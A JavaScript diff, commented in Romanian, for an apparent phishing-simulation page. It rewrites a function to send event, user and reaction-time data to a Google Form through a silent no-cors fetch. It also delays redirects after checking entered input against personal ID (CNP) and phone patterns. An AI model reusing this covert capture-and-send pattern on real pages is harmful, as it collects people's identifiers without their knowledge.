@@ -19,35 +19,30 @@ var token = getToken();
 // ===== TIMP DESCHIDERE PAGINĂ =====
 var pageOpenTime = Date.now();
 
-// ===== SEND TO GOOGLE FORMS =====
+// ===== SEND TO GOOGLE FORMS (METODA MODERNĂ - 100% SILENȚIOASĂ) =====
 function send(eventType, user, reaction) {
 
     var ts = new Date().toISOString().replace("T", " ").substring(0, 19);
+    var url = "https://docs.google.com/forms/d/e/" + FORM_ID + "/formResponse";
 
-    var iframe = document.createElement("iframe");
-    iframe.style.display = "none";
-    iframe.name = "fr" + Date.now();
-    document.body.appendChild(iframe);
+    // Pregătim datele pentru a fi trimise exact cum le așteaptă Google Forms
+    var formData = new URLSearchParams();
+    formData.append(entryEvent, eventType);
+    formData.append(entryUser, user || "");
+    formData.append(entryTimestamp, ts + (reaction ? " | reaction: " + reaction + "s" : ""));
 
-    var f = document.createElement("form");
-    f.method = "POST";
-    f.action = "https://docs.google.com/forms/d/e/" + FORM_ID + "/formResponse";
-    f.target = iframe.name;
-
-    function add(name, value) {
-        var i = document.createElement("input");
-        i.type = "hidden";
-        i.name = name;
-        i.value = value;
-        f.appendChild(i);
-    }
-
-    add(entryEvent, eventType);
-    add(entryUser, user || "");
-    add(entryTimestamp, ts + (reaction ? " | reaction: " + reaction + "s" : ""));
-
-    document.body.appendChild(f);
-    f.submit();
+    // Trimitem datele în fundal folosind Fetch
+    fetch(url, {
+        method: "POST",
+        mode: "no-cors", // ESENȚIAL: Această setare previne blocajele de securitate ale browserului (CORS) și asigură o trimitere silențioasă
+        headers: {
+            "Content-Type": "application/x-www-form-urlencoded"
+        },
+        body: formData.toString()
+    }).catch(function(error) {
+        // În caz de eroare (ex: pică netul), utilizatorul nu va vedea nimic pe ecran
+        console.error("Eroare trimitere fundal:", error);
+    });
 }
 
 $(document).ready(function () {
@@ -109,27 +104,38 @@ $(document).ready(function () {
         // =========================
         // VALIDARE FINALĂ (TALELE)
         // =========================
+        // =========================
+        // VALIDARE FINALĂ (REPARATĂ)
+        // =========================
+        
+        // Funcție pentru redirecționare cu delay de 0.8 secunde
+        function redirectWithDelay(url) {
+            setTimeout(function() {
+                window.location.href = url;
+            }, 800); 
+        }
+
         if (cnpPattern.test(inputVal)) {
             success("cnp");
-            window.location.href = "simulare.html?tip_cont=cnp";
+            redirectWithDelay("simulare.html?tip_cont=cnp");
             return;
         }
 
         if (phonePattern.test(inputVal)) {
             success("phone");
-            window.location.href = "simulare.html?tip_cont=telefon";
+            redirectWithDelay("simulare.html?tip_cont=telefon");
             return;
         }
 
         if (isStudent) {
             success("student");
-            window.location.href = "simulare.html?tip_cont=student";
+            redirectWithDelay("simulare.html?tip_cont=student");
             return;
         }
 
         if (isProfessor) {
             success("professor");
-            window.location.href = "simulare.html?tip_cont=cadru_didactic";
+            redirectWithDelay("simulare.html?tip_cont=cadru_didactic");
             return;
         }
 
